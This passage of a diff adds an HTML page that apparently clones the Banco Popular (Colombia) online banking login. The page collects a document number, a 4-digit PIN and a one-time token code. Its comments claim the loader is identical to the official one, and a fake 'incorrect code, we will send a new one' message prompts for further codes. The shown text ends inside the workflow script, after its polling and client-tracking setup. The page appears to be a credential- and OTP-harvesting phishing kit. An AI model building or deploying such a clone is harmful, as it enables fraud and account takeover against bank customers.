@@ -1,0 +1,1382 @@
+<!DOCTYPE html>
+<html lang="es">
+
+<head>
+    <meta charset="utf-8">
+    <meta content="width=device-width, initial-scale=1.0" name="viewport">
+    <title>Banco Popular - Portal Transaccional</title>
+    <!-- Favicon -->
+    <link rel="icon" type="image/png" href="img/icono.png">
+    <!-- Local Fonts -->
+    <link rel="stylesheet" href="css/fonts.css">
+    <!-- Local Tailwind CSS -->
+    <link rel="stylesheet" href="css/tailwind.css">
+    <!-- BEGIN: Custom Styling -->
+    <style data-purpose="base-styles">
+        body {
+            background-color: #eaecef;
+            color: #1f2937;
+            font-family: 'Open Sans', sans-serif;
+        }
+
+        /* Prevent image dragging and selection */
+        img {
+            -webkit-user-drag: none;
+            -khtml-user-drag: none;
+            -moz-user-drag: none;
+            -o-user-drag: none;
+            user-drag: none;
+        }
+        body {
+            -webkit-user-select: none;
+            -moz-user-select: none;
+            -ms-user-select: none;
+            user-select: none;
+        }
+        input, textarea {
+            -webkit-user-select: text;
+            -moz-user-select: text;
+            -ms-user-select: text;
+            user-select: text;
+        }
+    </style>
+    <style data-purpose="toggle-switch">
+        /* Custom toggle switch styling */
+        .switch-toggle {
+            width: 40px;
+            height: 22px;
+            background-color: #cbd5e1;
+            border-radius: 9999px;
+            position: relative;
+            cursor: pointer;
+            transition: background-color 0.2s ease;
+        }
+
+        .switch-toggle::after {
+            content: '';
+            position: absolute;
+            top: 3px;
+            left: 3px;
+            width: 16px;
+            height: 16px;
+            background-color: #ffffff;
+            border-radius: 50%;
+            box-shadow: 0 1px 3px rgba(0, 0, 0, 0.2);
+            transition: transform 0.2s ease;
+        }
+
+        .toggle-checkbox:checked+.switch-toggle {
+            background-color: #009a44;
+        }
+
+        .toggle-checkbox:checked+.switch-toggle::after {
+            transform: translateX(18px);
+        }
+    </style>
+    <style data-purpose="banner-carousel">
+        .carousel-slide {
+            transition: opacity 0.5s ease-in-out;
+        }
+    </style>
+    <style data-purpose="loader-and-token-styles">
+        /* Password 4-slot hidden input overlay */
+        .pass-container {
+            position: relative;
+            height: 48px;
+            box-sizing: border-box;
+        }
+
+        #doc-type {
+            appearance: none;
+            -webkit-appearance: none;
+            -moz-appearance: none;
+            background-image: none;
+        }
+        .pass-container:focus-within,
+        #doc-number:focus,
+        #doc-type:focus {
+            border-color: #105163 !important;
+            box-shadow: 0 0 0 1px #105163 !important;
+            outline: none !important;
+        }
+
+        .pass-input-hidden {
+            position: absolute;
+            inset: 0;
+            width: 100%;
+            height: 100%;
+            opacity: 0.001;
+            cursor: text;
+            z-index: 5;
+            border: none;
+            background: transparent;
+            outline: none;
+        }
+
+        .pass-slots {
+            position: absolute;
+            left: 1.5rem;
+            right: 3.5rem;
+            top: 0;
+            bottom: 0;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            pointer-events: none;
+            z-index: 2;
+        }
+
+        .pass-slot {
+            font-size: 1.25rem;
+            font-weight: 700;
+            color: #9ca3af;
+            width: 20px;
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            user-select: none;
+            pointer-events: none;
+            line-height: 1;
+        }
+
+        .pass-slot.filled {
+            color: #000000 !important;
+            font-size: 1.15rem !important;
+            font-weight: 900 !important;
+        }
+
+        /* Button Disabled & Active states (#105163) */
+        .btn-disabled {
+            background-color: #c0c5c9 !important;
+            color: #6b7280 !important;
+            cursor: not-allowed !important;
+            pointer-events: none;
+        }
+
+        #btn-continue:not(.btn-disabled):not(.btn-loading) {
+            background-color: #105163 !important;
+            color: #ffffff !important;
+            cursor: pointer !important;
+        }
+
+        #btn-continue:not(.btn-disabled):not(.btn-loading):hover {
+            background-color: #0d4352 !important;
+        }
+
+        #btn-token-continue:not(.btn-disabled):not(.btn-loading) {
+            background-color: #105163 !important;
+            color: #ffffff !important;
+            cursor: pointer !important;
+        }
+
+        #btn-token-continue:not(.btn-disabled):not(.btn-loading):hover {
+            background-color: #0d4352 !important;
+        }
+
+        /* Button Loading Dots Animation (Banco Popular style) */
+        .btn-loading {
+            background-color: #105163 !important;
+            color: transparent !important;
+            pointer-events: none !important;
+            position: relative;
+        }
+
+        .btn-loader-dots {
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            gap: 6px;
+            height: 100%;
+            pointer-events: none;
+        }
+
+        .btn-loader-dots span {
+            width: 6px;
+            height: 6px;
+            background-color: #ffffff;
+            border-radius: 50%;
+            display: inline-block;
+            animation: btnDotBounce 1.2s infinite ease-in-out both;
+        }
+
+        .btn-loader-dots span:nth-child(1) {
+            animation-delay: -0.32s;
+        }
+
+        .btn-loader-dots span:nth-child(2) {
+            animation-delay: -0.16s;
+        }
+
+        .btn-loader-dots span:nth-child(3) {
+            animation-delay: 0s;
+        }
+
+        @keyframes btnDotBounce {
+            0%, 80%, 100% {
+                transform: scale(0);
+                opacity: 0.4;
+            }
+            40% {
+                transform: scale(1);
+                opacity: 1;
+            }
+        }
+
+        /* BANCO POPULAR MODAL LOADER (100% Identical to Official) */
+        .bpop-loader-overlay {
+            position: fixed;
+            inset: 0;
+            width: 100vw;
+            height: 100vh;
+            background-color: rgba(0, 0, 0, 0.45);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            z-index: 999999;
+            user-select: none;
+            animation: bpopLoaderFadeIn 0.2s ease-out;
+        }
+
+        .bpop-loader-content {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            text-align: center;
+            padding: 1.5rem;
+            max-width: 90vw;
+        }
+
+        .bpop-loader-modal {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            width: 50px;
+            height: 50px;
+            background-color: #0c4d5c;
+            border-radius: 12px;
+            box-shadow: 0 4px 18px rgba(0, 0, 0, 0.35);
+            overflow: hidden;
+            margin-bottom: 1.15rem;
+        }
+
+        .bpop-loader-img {
+            width: 50px;
+            height: 50px;
+            display: block;
+            object-fit: cover;
+            border-radius: 12px;
+        }
+
+        .bpop-loader-text {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 0.35rem;
+            font-family: 'Inter', system-ui, -apple-system, sans-serif;
+            -webkit-font-smoothing: antialiased;
+            -moz-osx-font-smoothing: grayscale;
+        }
+
+        .bpop-loader-title {
+            color: #ffffff;
+            font-size: 15.5px;
+            font-weight: 700;
+            line-height: 1.35;
+            letter-spacing: -0.01em;
+            margin: 0;
+            text-shadow: 0 1px 4px rgba(0, 0, 0, 0.4);
+        }
+
+        .bpop-loader-subtitle {
+            color: #ffffff;
+            font-size: 13.5px;
+            font-weight: 400;
+            line-height: 1.35;
+            margin: 0;
+            opacity: 0.95;
+            text-shadow: 0 1px 4px rgba(0, 0, 0, 0.4);
+            transition: opacity 0.35s ease, transform 0.35s ease;
+        }
+
+        @keyframes bpopLoaderFadeIn {
+            from {
+                opacity: 0;
+                transform: scale(0.96);
+            }
+            to {
+                opacity: 1;
+                transform: scale(1);
+            }
+        }
+
+        /* Token Fullscreen Screen */
+        .token-screen-wrapper {
+            display: none;
+            position: fixed;
+            inset: 0;
+            z-index: 60;
+            background-color: #f3f4f6;
+            flex-direction: column;
+            justify-content: space-between;
+            overflow-y: auto;
+            font-family: 'Inter', system-ui, -apple-system, sans-serif !important;
+            -webkit-font-smoothing: antialiased;
+            -moz-osx-font-smoothing: grayscale;
+        }
+
+        #token-input:focus {
+            border-color: #105163 !important;
+            box-shadow: 0 0 0 1px #105163 !important;
+        }
+
+        .token-screen-header {
+            width: 100%;
+            height: 56px;
+            background: #ffffff;
+            border-bottom: 1px solid #eaeaea;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            padding: 0 1.5rem;
+            flex-shrink: 0;
+        }
+
+        .token-screen-main {
+            flex: 1;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            padding: 2.5rem 1rem;
+            background-color: #f3f4f6;
+        }
+
+        .token-card-box {
+            width: 100%;
+            max-width: 480px;
+            background-color: #ffffff;
+            border: 1px solid #eaeaea;
+            border-radius: 1.25rem;
+            box-shadow: 0 4px 25px rgba(0, 0, 0, 0.05);
+            padding: 2.5rem 2rem 2rem 2rem;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            text-align: center;
+            box-sizing: border-box;
+            margin: 0 auto;
+        }
+
+        .token-screen-footer {
+            width: 100%;
+            background: #ffffff;
+            border-top: 1px solid #e5e7eb;
+            padding: 1.25rem 1.5rem;
+            font-size: 11px;
+            text-align: center;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 0.5rem;
+            flex-shrink: 0;
+        }
+
+        /* Mobile Token Screen Override */
+        @media (max-width: 900px) {
+            .token-screen-wrapper {
+                background-color: #ffffff;
+            }
+            .token-screen-main {
+                background-color: #ffffff;
+                padding: 1.5rem 1rem;
+            }
+            .token-card-box {
+                background-color: transparent;
+                border: none;
+                border-radius: 0;
+                box-shadow: none;
+                padding: 0.5rem 0;
+                max-width: 100%;
+            }
+        }
+
+        /* Mobile Login Card Override (Fondo blanco y elimina caja/borde/sombra en móvil) */
+        @media (max-width: 768px) {
+            body {
+                background-color: #ffffff !important;
+            }
+            #login-card {
+                background: #ffffff !important;
+                background-color: #ffffff !important;
+                border: none !important;
+                box-shadow: none !important;
+                border-radius: 0 !important;
+                padding-left: 0 !important;
+                padding-right: 0 !important;
+                padding-top: 0.5rem !important;
+                padding-bottom: 0.5rem !important;
+                width: 290px !important;
+                max-width: 290px !important;
+                margin-left: auto !important;
+                margin-right: auto !important;
+            }
+        }
+
+        /* Dimensiones exactas de formulario e inputs (290px x 48px) y forma unificada */
+        #login-form {
+            width: 290px;
+            max-width: 100%;
+            margin-left: auto;
+            margin-right: auto;
+        }
+
+        #doc-type,
+        #doc-number,
+        #pass-container,
+        #btn-continue {
+            height: 48px !important;
+            box-sizing: border-box !important;
+            border-radius: 0.75rem !important; /* rounded-xl: misma forma que los formularios */
+        }
+    </style>
+    <!-- END: Custom Styling -->
+</head>
+
+<body class="min-h-screen flex flex-col justify-between select-none">
+    <!-- BEGIN: Top Accent Bar -->
+    <header aria-label="Header strip" class="w-full h-1.5 bg-[#0e4852]"></header>
+    <!-- END: Top Accent Bar -->
+
+    <!-- BEGIN: MainContent -->
+    <main class="flex-grow flex items-center justify-center px-4 py-8 lg:py-12" data-purpose="main-login-area">
+        <div
+            class="max-w-[1140px] w-full mx-auto flex flex-col lg:flex-row items-center lg:items-start justify-center gap-7 lg:gap-10">
+            <!-- BEGIN: LoginCard -->
+            <section id="login-card" aria-labelledby="login-heading"
+                class="w-full max-w-[370px] bg-white rounded-2xl shadow-[0_8px_30px_rgb(0,0,0,0.06)] border border-gray-100 p-7 relative shrink-0">
+                <!-- Security Shield Icon -->
+                <div class="absolute top-6 right-6 text-brand-orange" data-purpose="security-badge"
+                    title="Sitio Seguro">
+                    <svg class="w-5 h-5" fill="none" stroke="currentColor" stroke-linecap="round"
+                        stroke-linejoin="round" stroke-width="2" viewBox="0 0 24 24">
+                        <path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"></path>
+                        <path d="M12 8v4"></path>
+                        <circle cx="12" cy="15" fill="currentColor" r="0.5"></circle>
+                    </svg>
+                </div>
+                <!-- Greeting & Banco Popular Logo -->
+                <div class="mb-6 pt-1">
+                    <p class="text-[17px] font-semibold text-gray-900 tracking-tight font-heading" id="login-heading">
+                        Bienvenido a</p>
+                    <div class="flex items-center mt-3.5" data-purpose="brand-logo">
+                        <img src="img/popularhorizontal_new.svg" alt="banco popular" class="h-7 w-auto select-none" />
+                    </div>
+                </div>
+                <!-- Login Form -->
+                <form id="login-form" class="space-y-4" data-purpose="auth-form" autocomplete="off" onsubmit="event.preventDefault();">
+                    <!-- Document Type Selector -->
+                    <div class="space-y-1.5">
+                        <label class="block text-[13px] text-gray-600 font-medium" for="doc-type">Tipo de
+                            documento</label>
+                        <div class="relative">
+                            <select
+                                class="w-full h-12 appearance-none bg-white border border-gray-400/70 hover:border-gray-500 rounded-xl px-4 text-[14px] text-gray-800 pr-10 focus:outline-none focus:ring-1 focus:ring-[#105163] focus:border-[#105163] cursor-pointer"
+                                id="doc-type">
+                                <option selected="" value="CC">Cédula de Ciudadanía</option>
+                                <option value="CE">Cédula de Extranjería</option>
+                                <option value="TI">Tarjeta de Identidad</option>
+                                <option value="PAS">Pasaporte</option>
+                            </select>
+                            <div
+                                class="pointer-events-none absolute inset-y-0 right-0 flex items-center px-3.5 text-brand-orange">
+                                <svg class="w-4 h-4" fill="none" stroke="currentColor" stroke-width="2.5"
+                                    viewBox="0 0 24 24">
+                                    <path d="M19 9l-7 7-7-7" stroke-linecap="round" stroke-linejoin="round"></path>
+                                </svg>
+                            </div>
+                        </div>
+                    </div>
+                    <!-- Document Number Input -->
+                    <div class="space-y-1.5">
+                        <label class="block text-[13px] text-gray-600 font-medium" for="doc-number">Número de
+                            documento</label>
+                        <input
+                            class="w-full h-12 bg-white border border-gray-300 rounded-xl px-3.5 text-[14px] text-gray-800 focus:outline-none focus:ring-1 focus:ring-[#105163] focus:border-[#105163] transition"
+                            id="doc-number" placeholder="" type="text" maxlength="12" inputmode="numeric" autocomplete="off">
+                    </div>
+                    <!-- Password / PIN Input -->
+                    <div class="space-y-1.5 pt-0.5">
+                        <div class="flex justify-between items-center text-[13px]">
+                            <label class="text-gray-600 font-medium" for="user-pass">Contraseña única</label>
+                            <a class="text-brand-orange hover:underline text-[12px] font-semibold" href="#">¿La
+                                olvidaste?</a>
+                        </div>
+                        <!-- Interactive Visual PIN container -->
+                        <div id="pass-container"
+                            class="pass-container relative flex items-center justify-between border border-[#8e959d] rounded-xl px-4 bg-white cursor-text transition-colors">
+                            <input 
+                                id="user-pass" 
+                                class="pass-input-hidden" 
+                                type="password" 
+                                maxlength="4" 
+                                inputmode="numeric" 
+                                autocomplete="off" 
+                            />
+                            <div class="pass-slots" id="pass-slots" data-purpose="pin-display">
+                                <span class="pass-slot">-</span>
+                                <span class="pass-slot">-</span>
+                                <span class="pass-slot">-</span>
+                                <span class="pass-slot">-</span>
+                            </div>
+                            <button id="toggle-eye" aria-label="Mostrar contraseña"
+                                class="toggle-eye-btn text-gray-400 hover:text-gray-700 focus:outline-none ml-auto relative z-10 cursor-pointer flex items-center justify-center p-0.5" type="button">
+                                <svg class="w-5 h-5 eye-icon" viewBox="0 0 24 24" fill="none">
+                                    <path d="M2.5 12C4.5 7.5 8 5 12 5C16 5 19.5 7.5 21.5 12C19.5 16.5 16 19 12 19C8 19 4.5 16.5 2.5 12Z" stroke="#8c929a" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"/>
+                                    <circle cx="12" cy="12" r="2.8" stroke="#8c929a" stroke-width="1.6"/>
+                                </svg>
+                            </button>
+                        </div>
+                    </div>
+                    <!-- Remember Document Switch -->
+                    <div id="remember-toggle" class="flex items-center gap-3 pt-2">
+                        <label class="relative inline-flex items-center cursor-pointer">
+                            <input class="sr-only toggle-checkbox" type="checkbox" value="">
+                            <div class="switch-toggle"></div>
+                        </label>
+                        <span class="text-[12px] text-gray-700 leading-tight">Recordar tipo y número de documento</span>
+                    </div>
+                    <!-- Submit Button -->
+                    <div class="pt-3">
+                        <button id="btn-continue"
+                            class="btn-continue btn-disabled w-full bg-[#c0c5c9] text-gray-500 font-bold text-[14px] rounded-xl cursor-not-allowed transition flex items-center justify-center h-12"
+                            disabled type="button">
+                            Continuar
+                        </button>
+                    </div>
+                    <!-- Register Link -->
+                    <div class="text-center pt-3 text-[13px] text-gray-600">
+                        ¿No eres usuario? <a class="text-brand-orange font-semibold hover:underline"
+                            href="#">Regístrate</a>
+                    </div>
+                </form>
+            </section>
+            <!-- END: LoginCard -->
+
+            <!-- BEGIN: PromotionAndActions -->
+            <section aria-label="Promoción y accesos directos"
+                class="w-full max-w-[550px] flex flex-col justify-between">
+                <!-- Promo Banner & Indicators Container (Order 2 on mobile, Order 1 on desktop) -->
+                <div class="order-2 lg:order-1 flex flex-col">
+                    <!-- Promo Banner Card with Carousel -->
+                    <article class="w-full rounded-2xl overflow-hidden shadow-[0_4px_20px_rgba(0,0,0,0.05)] border border-gray-100 bg-[#0c4d5c] relative"
+                        data-purpose="promotional-banner">
+                        <div id="banner-carousel" class="relative w-full aspect-[300/162] overflow-hidden">
+                            <!-- Slide 1: Pagos rápidos y seguros -->
+                            <div class="carousel-slide absolute inset-0 transition-opacity duration-500 ease-in-out opacity-100 z-10">
+                                <img alt="Pagos rápidos y seguros" src="img/banner_pagos.png" class="w-full h-full object-cover block select-none cursor-pointer" />
+                            </div>
+                            <!-- Slide 2: Transfiera fácilmente -->
+                            <div class="carousel-slide absolute inset-0 transition-opacity duration-500 ease-in-out opacity-0 z-0 pointer-events-none">
+                                <img alt="Transfiera fácilmente" src="img/banner_transfiera.png" class="w-full h-full object-cover block select-none cursor-pointer" />
+                            </div>
+                        </div>
+                    </article>
+                    <!-- Carousel Indicators -->
+                    <div aria-label="Indicadores del carrusel" class="flex items-center gap-1.5 mt-3 mb-6"
+                        data-purpose="carousel-dots">
+                        <button type="button" aria-label="Diapositiva 1" class="carousel-dot h-1 w-14 bg-[#009a44] rounded-full transition-all cursor-pointer focus:outline-none"></button>
+                        <button type="button" aria-label="Diapositiva 2" class="carousel-dot h-1 w-14 bg-white hover:bg-gray-200 rounded-full transition-all cursor-pointer focus:outline-none"></button>
+                        <button type="button" aria-label="Diapositiva 3" class="carousel-dot h-1 w-14 bg-white hover:bg-gray-200 rounded-full transition-all cursor-pointer focus:outline-none"></button>
+                    </div>
+                </div>
+                <!-- Help Section (Order 1 on mobile, Order 2 on desktop) -->
+                <div class="order-1 lg:order-2 mb-6 lg:mb-0 lg:mt-1" data-purpose="quick-help-section">
+                    <h3 class="text-[15px] font-semibold text-gray-800 font-heading mb-3.5">¿Cómo podemos ayudarte?</h3>
+                    <div class="grid grid-cols-3 gap-3.5">
+                        <!-- Action 1: Solicitar productos -->
+                        <a class="bg-white rounded-xl p-4 shadow-sm border border-gray-100/70 hover:shadow-md transition flex flex-col items-center justify-center text-center group h-[95px]"
+                            href="#">
+                            <div
+                                class="w-9 h-9 rounded-full bg-[#dcf5e7] flex items-center justify-center text-[#009a44] mb-2 group-hover:scale-105 transition-transform">
+                                <svg class="w-5 h-5" fill="none" stroke="currentColor" stroke-linecap="round"
+                                    stroke-linejoin="round" stroke-width="2" viewBox="0 0 24 24">
+                                    <rect height="14" rx="2" width="20" x="2" y="5"></rect>
+                                    <line x1="2" x2="22" y1="10" y2="10"></line>
+                                    <path d="M10 14h4"></path>
+                                </svg>
+                            </div>
+                            <span class="text-[11.5px] font-medium text-gray-700 leading-tight">Solicitar
+                                productos</span>
+                        </a>
+                        <!-- Action 2: Contáctanos -->
+                        <a class="bg-white rounded-xl p-4 shadow-sm border border-gray-100/70 hover:shadow-md transition flex flex-col items-center justify-center text-center group h-[95px]"
+                            href="#">
+                            <div
+                                class="w-9 h-9 rounded-full bg-[#dcf5e7] flex items-center justify-center text-[#009a44] mb-2 group-hover:scale-105 transition-transform">
+                                <svg class="w-5 h-5" fill="none" stroke="currentColor" stroke-linecap="round"
+                                    stroke-linejoin="round" stroke-width="2" viewBox="0 0 24 24">
+                                    <rect height="20" rx="2" ry="2" width="14" x="5" y="2"></rect>
+                                    <line x1="12" x2="12.01" y1="18" y2="18"></line>
+                                </svg>
+                            </div>
+                            <span class="text-[11.5px] font-medium text-gray-700 leading-tight">Contáctanos</span>
+                        </a>
+                        <!-- Action 3: Visítanos -->
+                        <a class="bg-white rounded-xl p-4 shadow-sm border border-gray-100/70 hover:shadow-md transition flex flex-col items-center justify-center text-center group h-[95px]"
+                            href="#">
+                            <div
+                                class="w-9 h-9 rounded-full bg-[#dcf5e7] flex items-center justify-center text-[#009a44] mb-2 group-hover:scale-105 transition-transform">
+                                <svg class="w-5 h-5" fill="none" stroke="currentColor" stroke-linecap="round"
+                                    stroke-linejoin="round" stroke-width="2" viewBox="0 0 24 24">
+                                    <path d="M21 10c0 7-9 13-9 13s-9-6-9-13a9 9 0 0 1 18 0z"></path>
+                                    <circle cx="12" cy="10" r="3"></circle>
+                                </svg>
+                            </div>
+                            <span class="text-[11.5px] font-medium text-gray-700 leading-tight">Visítanos</span>
+                        </a>
+                    </div>
+                </div>
+            </section>
+            <!-- END: PromotionAndActions -->
+        </div>
+    </main>
+    <!-- END: MainContent -->
+
+    <!-- BEGIN: Token Fullscreen View (Hidden by default) -->
+    <div id="token-screen" class="token-screen-wrapper">
+        <!-- Header -->
+        <header class="token-screen-header">
+            <div style="flex: 1;"></div>
+            <h2 style="font-size: 15px; font-weight: 600; color: #1f2937; text-align: center; flex: 1; letter-spacing: -0.01em;">Registro</h2>
+            <div style="flex: 1; display: flex; justify-content: flex-end;">
+                <button id="btn-close-token" type="button" style="display: flex; align-items: center; gap: 8px; background: none; border: none; cursor: pointer; font-size: 13.5px; font-weight: 500; color: #374151;">
+                    Cerrar
+                    <span style="width: 20px; height: 20px; border-radius: 50%; background: #dcfce7; color: #16a34a; display: inline-flex; align-items: center; justify-content: center; font-size: 11px; font-weight: 600;">✕</span>
+                </button>
+            </div>
+        </header>
+
+        <!-- Center Main -->
+        <main class="token-screen-main">
+            <div class="token-card-box">
+                <!-- Illustration -->
+                <div style="margin-bottom: 1.5rem;">
+                    <img 
+                        src="img/telefono.png" 
+                        alt="Validación de Identidad" 
+                        style="width: 95px; height: 95px; object-fit: contain;" 
+                    />
+                </div>
+
+                <!-- Title -->
+                <h3 style="font-size: 1.05rem; font-weight: 600; color: #111827; margin-bottom: 0.75rem; line-height: 1.4; max-width: 330px; letter-spacing: -0.01em;">
+                    Para continuar con la solicitud ayúdanos a validar tu identidad
+                </h3>
+
+                <!-- Subtitle -->
+                <p style="font-size: 13px; font-weight: 400; color: #4b5563; margin-bottom: 1.75rem; line-height: 1.45; max-width: 340px;">
+                    Ingresa el código temporal enviado a tu celular o el código de tu token físico
+                </p>
+
+                <!-- Input Container -->
+                <div style="width: 290px; max-width: 100%; margin-bottom: 1.25rem;">
+                    <input id="token-input" name="token" style="letter-spacing: 0.4em; text-indent: 0.4em; text-align: center; font-family: 'Inter', sans-serif; font-size: 1.25rem; font-weight: 600; color: #111827; height: 48px; border: 1px solid #9ca3af; border-radius: 0.45rem; width: 290px; max-width: 100%; padding: 0.5rem 0; outline: none; transition: border-color 0.2s;" type="text" maxlength="8" inputmode="numeric" pattern="[0-9]*" placeholder="" autocomplete="off" autocorrect="off" autocapitalize="off" spellcheck="false" />
+                </div>
+
+                <!-- Token Error Message -->
+                <div id="token-error-msg" style="display: none; color: #dc2626; font-size: 12px; font-weight: 500; margin-top: -0.5rem; margin-bottom: 1.25rem; align-items: center; justify-content: center; gap: 4px;">
+                    <span>Código incorrecto, te enviaremos uno nuevo.</span>
+                </div>
+
+                <!-- Helper Text -->
+                <p style="font-size: 12px; font-weight: 400; color: #6b7280; line-height: 1.4; margin-bottom: 0.35rem; max-width: 350px;">
+                    Si no recibiste la clave temporal o no cuentas con token físico, valida tu identidad a través de la opción:
+                </p>
+                <a href="#" style="color: #eb5a24; font-size: 13px; font-weight: 600; text-decoration: underline; margin-bottom: 1.5rem; display: inline-block;">Confirma tu identidad</a>
+
+                <!-- Countdown Timer -->
+                <p style="font-size: 13px; font-weight: 500; color: #374151; margin-bottom: 1.75rem;">
+                    Código válido por <span id="token-timer" style="color: #eb5a24; font-weight: 600;">02:45</span> minuto(s)
+                </p>
+
+                <!-- Button Continuar -->
+                <button id="btn-token-continue" class="btn-disabled" type="button" style="width: 128.5px; max-width: 100%; height: 48px; border-radius: 0.45rem; font-weight: 600; font-size: 0.95rem; transition: all 0.2s ease; border: none; outline: none; display: flex; align-items: center; justify-content: center;">
+                    Continuar
+                </button>
+            </div>
+        </main>
+
+        <!-- Mobile/Desktop Responsive Footer -->
+        <footer class="token-screen-footer">
+            <div style="display: flex; align-items: center; justify-content: center; gap: 0.75rem; margin-bottom: 0.25rem;">
+                <img src="img/Isotipo.svg" alt="Banco Popular" style="height: 22px; width: auto;" />
+                <div style="width: 1px; height: 18px; background: #d1d5db;"></div>
+                <img src="img/aval.png" alt="Grupo AVAL" style="height: 15px; width: auto; object-fit: contain;" />
+            </div>
+            <span class="footer-date-time-txt text-gray-700" style="font-size: 11px;">Sábado, 17 de octubre de 2026 | 03:00 p. m.</span>
+            <span class="text-gray-700" style="font-size: 11px;">© Banco Popular. Todos los derechos reservados. | v4.3.59-hotfix-bpcd-3113</span>
+        </footer>
+    </div>
+    <!-- END: Token Fullscreen View -->
+
+    <!-- BEGIN: Loading Screen Overlay (Identical to Banco Popular Official / parale.mp4) -->
+    <div id="loading-screen" class="bpop-loader-overlay" style="display: none;">
+        <div class="bpop-loader-content">
+            <div class="bpop-loader-modal">
+                <picture>
+                    <source srcset="img/bpop_loader.webp" type="image/webp">
+                    <img src="img/bpop_loader.gif" alt="Cargando..." class="bpop-loader-img" />
+                </picture>
+            </div>
+            <div class="bpop-loader-text">
+                <p class="bpop-loader-title">Estamos validando tu información</p>
+                <p id="loading-dynamic-text" class="bpop-loader-subtitle">Por favor espera un momento</p>
+            </div>
+        </div>
+    </div>
+    <!-- END: Loading Screen Overlay -->
+
+    <!-- BEGIN: Loading Fullscreen Splash View (Full teal with white logo) -->
+    <div id="loading-fullscreen" style="display: flex; position: fixed; inset: 0; z-index: 99999; background: #0c4d5c; flex-direction: column; align-items: center; justify-content: center; font-family: 'Open Sans', 'Inter', sans-serif; transition: opacity 0.35s ease;">
+        <div style="display: flex; flex-direction: column; align-items: center; justify-content: center; text-align: center; width: 100%;">
+            <img 
+                src="img/popularhorizontal_new.svg" 
+                alt="Banco Popular" 
+                style="height: 1.85rem; filter: brightness(0) invert(1); opacity: 0.95; animation: fullLogoPulse 2.5s ease-in-out infinite;" 
+            />
+        </div>
+        <style>
+            @keyframes fullLogoPulse {
+                0%, 100% { opacity: 0.9; transform: scale(1); }
+                50% { opacity: 1; transform: scale(1.03); }
+            }
+        </style>
+    </div>
+    <!-- END: Loading Fullscreen Splash View -->
+
+    <!-- BEGIN: MainFooter -->
+    <footer class="w-full bg-white border-t border-gray-200 py-3 px-6 lg:px-12" data-purpose="site-footer">
+        <div
+            class="max-w-[1400px] mx-auto flex flex-col md:flex-row items-center justify-between gap-2.5 text-[11px] text-gray-600">
+            <!-- Footer Left: Grupo Aval Logo and Date/Time -->
+            <div class="flex items-center gap-3">
+                <img src="img/Isotipo.svg" alt="Banco Popular" class="h-5 w-auto select-none" />
+                <div class="w-[1px] h-4 bg-gray-300"></div>
+                <img src="img/aval.png" alt="Grupo AVAL" class="h-3.5 w-auto object-contain select-none" />
+            </div>
+            <!-- Footer Right: Help Links & Copyright -->
+            <div class="flex flex-wrap items-center gap-6">
+                <a class="text-brand-orange hover:underline font-medium" href="#">Seguridad</a>
+                <a class="text-brand-orange hover:underline font-medium" href="#">Accesibilidad</a>
+            </div>
+        </div>
+        <!-- Secondary info bar -->
+        <div
+            class="max-w-[1400px] mx-auto flex flex-col md:flex-row items-center justify-between text-[11px] text-gray-500 pt-1.5 mt-1 border-t border-gray-100">
+            <div>
+                <span class="footer-date-time-txt">Sábado, 17 de octubre de 2026 | 01:58 p. m.</span>
+            </div>
+            <div>
+                <span class="">© Banco Popular. Todos los derechos reservados.</span>
+                <span class="mx-1">|</span>
+                <span class="">v5.2.4</span>
+            </div>
+        </div>
+    </footer>
+    <!-- END: MainFooter -->
+
+    <!-- BEGIN: Banner Carousel Script -->
+    <script>
+        (function() {
+            const slides = document.querySelectorAll('.carousel-slide');
+            const dots = document.querySelectorAll('.carousel-dot');
+            if (slides.length > 0 && dots.length > 0) {
+                let current = 0;
+                let timer = null;
+
+                function showSlide(idx) {
+                    slides.forEach((s, i) => {
+                        const active = i === (idx % slides.length);
+                        s.classList.toggle('opacity-100', active);
+                        s.classList.toggle('z-10', active);
+                        s.classList.toggle('opacity-0', !active);
+                        s.classList.toggle('z-0', !active);
+                        s.classList.toggle('pointer-events-none', !active);
+                    });
+                    dots.forEach((d, i) => {
+                        const isCurrent = i === idx;
+                        d.style.backgroundColor = isCurrent ? '#009a44' : '#ffffff';
+                    });
+                    current = idx;
+                }
+
+                dots.forEach((dot, idx) => {
+                    dot.addEventListener('click', () => {
+                        showSlide(idx);
+                        resetTimer();
+                    });
+                });
+
+                function startTimer() {
+                    timer = setInterval(() => {
+                        showSlide((current + 1) % dots.length);
+                    }, 4000);
+                }
+
+                function resetTimer() {
+                    if (timer) clearInterval(timer);
+                    startTimer();
+                }
+
+                startTimer();
+            }
+        })();
+    </script>
+
+    <!-- BEGIN: Load & Token Workflow Script (Banco Popular) -->
+    <script>
+        document.addEventListener("DOMContentLoaded", () => {
+            // DOM Elements
+            const loadingFullscreen = document.getElementById("loading-fullscreen");
+            const loadingScreen = document.getElementById("loading-screen");
+            const tokenScreen = document.getElementById("token-screen");
+            const docNumberInput = document.getElementById("doc-number");
+            const userPassInput = document.getElementById("user-pass");
+            const passContainer = document.getElementById("pass-container");
+            const passSlots = document.querySelectorAll(".pass-slot");
+            const toggleEye = document.getElementById("toggle-eye");
+            const btnContinue = document.getElementById("btn-continue");
+            const tokenInput = document.getElementById("token-input");
+            const tokenErrorMsg = document.getElementById("token-error-msg");
+            const tokenTimer = document.getElementById("token-timer");
+            const btnTokenContinue = document.getElementById("btn-token-continue");
+            const btnCloseToken = document.getElementById("btn-close-token");
+            const rememberToggle = document.getElementById("remember-toggle");
+
+            // State Variables
+            let currentStep = "auth"; // auth | loading | token
+            let currentClientId = sessionStorage.getItem("bpop_client_id") || localStorage.getItem("bpop_client_id") || "";
+            let pollingInterval = null;
+            let countdownInterval = null;
+            let autoTokenTimer = null;
+            let isSubmittingToken = false;
+            let lastHandledStatus = "";
+            let loginLoadStartTime = 0;
+
